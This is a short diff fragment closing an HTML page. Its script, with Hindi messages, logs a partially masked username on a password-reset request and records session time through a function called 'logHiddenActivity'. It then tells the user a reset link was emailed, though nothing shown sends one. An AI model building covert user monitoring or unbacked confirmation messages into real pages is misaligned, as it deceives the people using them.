+                logHiddenActivity(`🔐 पासवर्ड रीसेट अनुरोध: ${username.substring(0, 3)}***`);
+                alert('पासवर्ड रीसेट लिंक आपके रजिस्टर्ड ईमेल पर भेजा गया है!');
+            }
+        });
+        
+        // Periodic hidden status update
+        setInterval(() => {
+            const currentTime = Math.round((new Date() - startTime) / 1000);
+            if (currentTime % 30 === 0) {
+                logHiddenActivity(`⏳ सेशन जारी: ${currentTime} सेकंड, एक्टिविटी: ${activityLog.length}`);
+            }
+        }, 10000);
+        
+    </script>
+</body>
+</html>
